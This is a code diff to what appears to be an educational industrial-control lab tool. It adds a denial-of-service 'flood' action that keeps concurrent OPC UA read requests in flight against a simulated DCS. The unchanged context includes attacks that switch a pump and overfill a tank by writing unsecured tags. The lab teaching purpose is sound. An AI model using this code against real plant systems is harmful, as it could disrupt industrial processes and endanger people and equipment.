@@ -5,6 +5,7 @@
     python "FAULT OR ATTACK.py" --opcua-attack pump-off     release it
     python "FAULT OR ATTACK.py" --opcua-attack overfill     raise the level setpoint to 98 %
     python "FAULT OR ATTACK.py" --opcua-attack reset-fill   put it back
+    python "FAULT OR ATTACK.py" --opcua-attack flood        keep the DCS busy with read requests for 20 s (denial of service)
     add  --opcua opc.tcp://192.168.1.50:4840/fault-or-attack/  to attack the control laptop across your own Wi-Fi
 
 Why it works: the simulated DCS runs with no OPC UA security, like many installs in the field. OPC UA itself can
@@ -24,11 +25,12 @@ from . import default_url, require
 from .security import CERT_DIR, CONSOLE, explain, secure_client
 from .tags import FILL_TAG, FORCE_TAG, NAMESPACE, PROCESS_TAGS
 
-ACTIONS = ("browse", "pump-on", "pump-off", "overfill", "reset-fill")
+ACTIONS = ("browse", "pump-on", "pump-off", "overfill", "reset-fill", "flood")
+FLOOD_WORKERS = 8          # requests kept in flight at once during a flood
 
 
 def run(action: str, url: str | None = None, level: float = 98.0, say=print, user: str | None = None,
-        password: str | None = None, cert_dir=None) -> bool:
+        password: str | None = None, cert_dir=None, seconds: float = 20.0) -> bool:
     """Run one attack. Returns True if it got through, False if the DCS refused it (secure mode)."""
     if action not in ACTIONS:
         raise ValueError(f"Unknown OPC UA attack {action!r}. Choose from {list(ACTIONS)}")
@@ -39,11 +41,29 @@ def run(action: str, url: str | None = None, level: float = 98.0, say=print, use
                          "allowed. Attack only your own lab DCS, on a network you own.")
     require()
     return asyncio.run(_attack(action, url, level, say, (user or CONSOLE) if password else None, password,
-                               cert_dir or CERT_DIR))
+                               cert_dir or CERT_DIR, seconds))
+
+
+async def _flood(client, node, seconds: float, say) -> int:
+    """Keep the DCS busy answering read requests for `seconds`."""
+    loop = asyncio.get_running_loop()
+    end, sent = loop.time() + seconds, 0
+
+    async def worker():
+        nonlocal sent
+        while loop.time() < end:
+            await client.read_attributes([node])
+            sent += 1
+
+    say(f"Flooding the DCS with read requests for {seconds:.0f} s ...")
+    await asyncio.gather(*(worker() for _ in range(FLOOD_WORKERS)))
+    say(f"Sent {sent} requests ({sent / seconds:.0f} a second). An overloaded DCS starts missing its own sensor "
+        "updates: watch the console.")
+    return sent
 
 
 async def _attack(action: str, url: str, level: float, say, user: str | None, password: str | None,
-                  cert_dir) -> bool:
+                  cert_dir, seconds: float = 20.0) -> bool:
     from asyncua import Client, ua
     client = Client(url, timeout=4)
     try:
@@ -75,6 +95,8 @@ async def _attack(action: str, url: str, level: float, say, user: str | None, pa
                 say(f"  {tag:<18} {shown}" + ("   <- writable" if tag in (FORCE_TAG, FILL_TAG) else ""))
             say("Every tag read anonymously: the DCS has no OPC UA security turned on." if not password else
                 "Reading works with the console account; writing will not (it is read-only).")
+        elif action == "flood":
+            await _flood(client, node(PROCESS_TAGS["sensor"][0]), seconds, say)
         elif action in ("pump-on", "pump-off"):
             on = action == "pump-on"
             try:
